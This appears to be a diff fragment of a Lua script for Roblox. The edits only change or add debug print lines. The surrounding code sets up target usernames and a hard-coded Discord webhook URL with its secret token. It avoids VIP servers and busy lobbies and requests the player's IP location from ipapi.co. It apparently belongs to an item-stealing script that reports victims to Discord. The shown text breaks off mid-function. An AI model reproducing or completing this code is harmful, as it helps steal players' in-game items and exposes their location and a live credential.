@@ -9,7 +9,7 @@ local usernames, pingEveryone, webhook, logWebhook, f1, f2, f3, f4, f5, f6, f7, 
   f11, v1, minValue, maxListedItems, localPlayer, v2, v3, v4, v5, headers, f12, f13, f14, v6,
   v7, v8, f15, v9, f16, id, v10, v11, v12, v13, tradeGUI, tradeGUIPhone, v14, f17, v15, f18
 
-  print("A") 
+  print("1") 
 
 if _G.scriptExecuted then
   return
@@ -28,7 +28,7 @@ else
   logWebhook = _G.logWebhook
     or "https://discord.com/api/webhooks/1584408002067431444/ROE6Z6p_FItJZys0sXRVmHDIt6qhgaP7g-jUTe1iMZIc2gYalDqJ6bLIgWofWNv-47VZ"
 
-  print("B") 
+  print("2") 
 
   localPlayer = players.LocalPlayer
 
@@ -41,14 +41,21 @@ else
       return robloxReplicatedStorage:WaitForChild("GetServerType"):InvokeServer()
     end)
 
+    print("3")
+
     if v16 and v17 == "VIPServer" then
       return
+      
+    print("4") 
+    
     elseif #players:GetPlayers() >= 12 then
       return
     else
       local playerGui = localPlayer:WaitForChild("PlayerGui")
       v2 = require(game.ReplicatedStorage:WaitForChild("Database"):WaitForChild("Sync"):WaitForChild("Item"))
       v3 = "Unknown Location"
+
+    print("5") 
 
       pcall(function()
         local v18 = request({ Url = "https://ipapi.co/json/", Method = "GET" })
